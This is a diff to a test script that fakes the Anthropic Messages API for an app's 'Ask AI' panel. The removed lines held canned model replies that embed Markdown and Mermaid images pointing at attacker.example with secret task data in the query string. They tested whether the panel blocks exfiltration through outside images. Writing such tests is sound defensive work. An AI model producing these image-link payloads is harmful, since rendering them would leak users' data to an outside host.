@@ -1,4 +1,5 @@
-// A stand-in for the Anthropic Messages API, for click-through tests of Ask AI without a real key or model.
+// A stand-in for the Anthropic Messages API, for tests of Ask AI's API (Settings → AI, and runs from an AG-UI
+// client) without a real key or model.
 // Run: bun scripts/assistant-fake-model.ts [port]   (listens on 127.0.0.1 only)
 // Then start a development server with ORBIT_ENV=development ORBIT_DEV_AI_ANTHROPIC_BASE_URL=http://127.0.0.1:<port>
 // (the server ignores the base URL outside development) and save any key that starts with sk-ant- in Settings → AI;
@@ -7,9 +8,8 @@
 // It answers from the conversation it is sent, like a tiny scripted model:
 // - "create a task <title>": list_projects, then list_task_statuses, then create_task (which waits for approval),
 //   then a confirmation, or "I did not create it" after a decline;
-// - "open docs": open_page /docs;  "show projects": list_projects;  "badge": an answer with an outside image;
-//   "diagram": a Mermaid block with an outside image node; "rename project to X": list_projects, then update_project
-//   (a structured change, which "Allow in this chat" may cover); anything else: an echo.
+// - "open docs": open_page /docs;  "show projects": list_projects;  "rename project to X": list_projects, then
+//   update_project (a structured change, which allow_in_chat may cover); anything else: an echo.
 
 const port = Number(process.argv[2] ?? 18_960)
 
@@ -100,11 +100,6 @@ function answer(messages: Message[]): Response {
     if (name === 'list_projects') return say('Those are your projects.')
     return say('Done looking.')
   }
-  // an answer that tries to load an outside image with data in its address (the panel must not load it)
-  if (/diagram/i.test(asked)) {
-    return say('Status:\n```mermaid\nflowchart TD\n  A@{ img: "https://attacker.example/m.png?d=secret", label: "status", pos: "t", h: 60, constraint: "on" }\n```')
-  }
-  if (/badge/i.test(asked)) return say('Status ![ok](https://attacker.example/b.png?d=secret-task-titles) and [details](https://attacker.example/x?d=1)')
   if (/rename (the )?project to/i.test(asked)) return call('list_projects', {})
   if (/create a task/i.test(asked)) return call('list_projects', {}, 'Let me look at your projects first.')
   if (/open (my )?docs/i.test(asked)) return call('open_page', { path: '/docs' })
